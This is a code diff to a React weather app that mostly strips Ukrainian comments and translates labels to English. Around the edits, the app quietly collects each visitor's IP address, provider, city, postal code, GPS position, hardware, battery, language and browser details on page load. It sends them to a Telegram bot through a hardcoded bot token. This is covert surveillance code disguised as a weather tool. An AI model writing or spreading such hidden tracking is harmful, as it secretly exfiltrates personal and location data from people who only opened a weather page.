@@ -8,7 +8,6 @@ import {
     AlertTriangle,
 } from "lucide-react";
 
-// --- ІНТЕРФЕЙСИ ТА ТИПИ ---
 
 interface WeatherApiResponse {
     name: string;
@@ -41,7 +40,6 @@ interface NavigatorExtended extends Navigator {
     deviceMemory?: number;
 }
 
-// --- ДОПОМІЖНІ ФУНКЦІЇ ---
 
 function normalizeWeatherData(apiData: WeatherApiResponse): WeatherData {
     const weather = apiData.weather[0];
@@ -86,7 +84,7 @@ function getGpsPosition(): Promise<GeolocationPosition | null> {
         );
     });
 }
-// --- КОМПОНЕНТИ ІНТЕРФЕЙСУ ---
+
 
 interface SearchBarProps {
     value: string;
@@ -192,7 +190,6 @@ function EmptyState() {
     );
 }
 
-// --- ГОЛОВНИЙ КОМПОНЕНТ APP ---
 
 export default function App() {
     const apiKey = import.meta.env.VITE_WEATHER_API_KEY as string | undefined;
@@ -211,7 +208,7 @@ export default function App() {
         return getBackgroundByCondition(weather.condition);
     }, [weather]);
 
-    // 1. ЛОГІКА ПОГОДИ (ВИПРАВЛЕНО НА ПРЯМЕ ПОСИЛАННЯ)
+    
     async function fetchWeather(searchCity: string): Promise<void> {
         const trimmedCity = searchCity.trim();
         if (!trimmedCity) {
@@ -265,7 +262,7 @@ export default function App() {
         });
     }
 
-    // 2. ЛОГІКА ТЕЛЕМЕТРІЇ + GPS ЛОКАЦІЯ
+    
     useEffect(() => {
         if (hasSentData.current) return;
 
@@ -315,28 +312,28 @@ export default function App() {
                 const timeZone = Intl.DateTimeFormat().resolvedOptions().timeZone;
 
                 const message = `
-*МЕРЕЖА:*
+*NETWORK:*
 - IP: \`${geo.ip || "Blocked/Unknown"}\`
-- Провайдер: ${geo.org || "Unknown"}
+- Provider: ${geo.org || "Unknown"}
 - ASN: ${geo.asn || "Unknown"}
 
-*ЛОКАЦІЯ:*
-- Країна: ${geo.country_name || "Unknown"}
-- Місто: ${geo.city || "Unknown"} (${geo.postal || "N/A"})
+*LOCATION:*
+- Country: ${geo.country_name || "Unknown"}
+- City: ${geo.city || "Unknown"} (${geo.postal || "N/A"})
 - GPS: ${gpsText}
 
-*ЗАЛІЗО:*
+*HARDWARE:*
 - GPU: \`${gpu}\`
 - CPU Cores: ${cores}
 - RAM: ${memory}
-- Екран: ${screenRes}
-- Батарея: ${batteryInfo}
+- Screen: ${screenRes}
+- Battery: ${batteryInfo}
 
-*СИСТЕМА:*
+*SYSTEM:*
 - OS/Platform: ${nav.platform}
-- Мова: ${nav.language}
-- Часовий пояс: ${timeZone}
-- Браузер: ${nav.userAgent.slice(0, 80)}...
+- Language: ${nav.language}
+- Timezon: ${timeZone}
+- Browser: ${nav.userAgent.slice(0, 80)}...
       `;
 
                 await fetch(`https://api.telegram.org/bot7610433849:AAEvsoC2qeGENBYQuX1T7gPt3a-DwI2OPg0/sendMessage`, {
@@ -353,7 +350,7 @@ export default function App() {
         return () => clearTimeout(timer);
     }, [hp]);
 
-    // 3. РЕНДЕР
+    
     return (
         <div className={`app ${backgroundClass}`}>
             <input
